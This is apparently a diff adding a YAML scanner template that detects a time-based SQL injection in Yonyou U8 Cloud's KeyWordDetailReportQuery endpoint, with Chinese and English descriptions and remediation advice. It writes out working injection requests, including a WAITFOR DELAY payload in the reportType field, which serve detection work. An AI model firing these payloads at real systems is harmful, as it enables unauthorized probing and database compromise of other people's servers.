@@ -1,0 +1,92 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0330
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /servlet/~iufo/nc.itf.iufo.mobilereport.data.KeyWordDetailReportQuery
+    Headers: ""
+    PostData: '{"reportType":"'';1--","usercode":"18701014496","keyword":[{"keywordPk":"1","keywordValue":"1","keywordIndex":1}]}'
+    AdditionalParams: ""
+    Remark: 第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /servlet/~iufo/nc.itf.iufo.mobilereport.data.KeyWordDetailReportQuery
+    Headers: ""
+    PostData: '{"reportType":"'';WAITFOR DELAY ''0:0:5''--","usercode":"18701014496","keyword":[{"keywordPk":"1","keywordValue":"1","keywordIndex":1}]}'
+    AdditionalParams: ""
+    Remark: 第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 6000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友U8_cloud_KeyWordDetailReportQuery_SQL注入漏洞
+    Description: |-
+      ```
+      POST /servlet/~iufo/nc.itf.iufo.mobilereport.data.KeyWordDetailReportQuery  HTTP/1.1
+      host:127.0.0.1
+
+      {"reportType":"';WAITFOR DELAY '0:0:5'--","usercode":"18701014496","keyword":[{"keywordPk":"1","keywordValue":"1","keywordIndex":1}]}
+      ```
+
+      ![19d957a16fb12f9edddbd99a2dbd081a](https://github.com/wy876/POC/assets/139549762/dfc8e10e-b1f8-41db-8dd2-e23c5c47b249)
+      【判定依据（耗时基线）】第二步带延时 payload（`WAITFOR DELAY '0:0:5'`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+      目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+    AffectedProducts: 指纹：app="用友U8 Cloud"
+  en:
+    Name: Yonyou U8_cloud KeyWordDetailReportQuery SQL Injection Vulnerability
+    Description: |-
+      ```
+      POST /servlet/~iufo/nc.itf.iufo.mobilereport.data.KeyWordDetailReportQuery  HTTP/1.1
+      host:127.0.0.1
+
+      {"reportType":"';WAITFOR DELAY '0:0:5'--","usercode":"18701014496","keyword":[{"keywordPk":"1","keywordValue":"1","keywordIndex":1}]}
+      ```
+
+      ![19d957a16fb12f9edddbd99a2dbd081a](https://github.com/wy876/POC/assets/139549762/dfc8e10e-b1f8-41db-8dd2-e23c5c47b249)
+      [Judgment basis (timing baseline)] The second step carries a time-delay payload (`WAITFOR DELAY '0:0:5'`); it is judged when the elapsed time ≥ the first step's baseline elapsed time + 6000ms. The **measured elapsed time of the non-injected request** within the same scan is used as the baseline, adapting to the target and network (an absolute threshold always produces false positives on slow networks).
+      Target-side caching/rate limiting/jitter can interfere; the payload's database dialect must match the target.
+    Solution: Use parameterized queries/prepared statements; perform type and whitelist validation on input; apply least privilege to database accounts; apply rate limiting and timeout controls to the endpoint (to reduce the impact of heavy-payload injection).
+    AffectedProducts: 'Fingerprint: app="用友U8 Cloud"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
